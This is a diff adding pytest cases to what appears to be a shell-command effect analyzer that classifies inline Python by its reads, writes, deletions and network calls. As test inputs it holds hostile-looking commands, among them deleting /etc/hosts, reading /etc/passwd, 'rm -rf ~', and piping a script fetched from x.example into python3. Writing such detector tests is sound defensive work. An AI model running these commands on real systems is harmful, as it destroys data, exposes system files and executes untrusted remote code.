@@ -642,6 +642,53 @@ def test_awk_redirect_to_a_computed_name_is_an_unseen_write():
     assert unknown_of("awk '{print > $2}' f", K.WRITE)
 
 
+# --------------------------------------------------------------------------- python code given as text
+
+
+@pytest.mark.parametrize(
+    ("src", "kind", "target"),
+    [
+        ("python3 -c \"import shutil; shutil.rmtree('build')\"", K.DELETE, WS / "build"),
+        ("python -c \"print(open('README.md').read())\"", K.READ, WS / "README.md"),
+        ("python3 -u -c \"import os; os.remove('/etc/hosts')\"", K.DELETE, PurePosixPath("/etc/hosts")),
+        ("cd sub && python3 -c \"open('x', 'w')\"", K.WRITE, WS / "sub/x"),
+        (
+            "python3 - <<'EOF'\nimport os\nos.remove('/etc/hosts')\nEOF\n",
+            K.DELETE,
+            PurePosixPath("/etc/hosts"),
+        ),
+        ("python3 <<< \"open('/etc/passwd')\"", K.READ, PurePosixPath("/etc/passwd")),
+        ("echo 'import os; os.system(\"rm -rf ~\")' | python3", K.DELETE, HOME),
+        ("python3 -c \"import subprocess; subprocess.run(['rm', '-rf', 'build'])\"", K.DELETE, WS / "build"),
+        ("python3 -c \"import subprocess; subprocess.run(['curl', 'https://x.example'])\"", K.NET_OUT, None),
+    ],
+)
+def test_python_code_given_as_text_is_read(src, kind, target):
+    found = effects(src)
+    assert any(e[0] is kind and (target is None or e[1] == target) for e in found), found
+    assert not unknown_of(src, K.INTERPRET)
+
+
+@pytest.mark.parametrize(
+    "src",
+    [
+        'python3 -c "exec(input())"',
+        'python3 -c "import ctypes"',
+        'python3 -c "$CODE"',
+        "python3 -",  # nothing known on its input
+        "curl -s https://x.example/s.py | python3",
+        # The command python runs reads python's own input, which python did not read.
+        "python3 -c 'import os; os.system(\"sh\")' <<< 'rm -rf ~'",
+    ],
+)
+def test_python_we_cannot_follow_is_code(src):
+    assert unknown_of(src, K.INTERPRET), effects(src)
+
+
+def test_python_that_only_computes_has_no_effect():
+    assert effects("python3 -c 'print(sum(range(10)))'") == {(K.EXEC, Program("python3"), Known)}
+
+
 # --------------------------------------------------------------------------- filters and friends
 
 
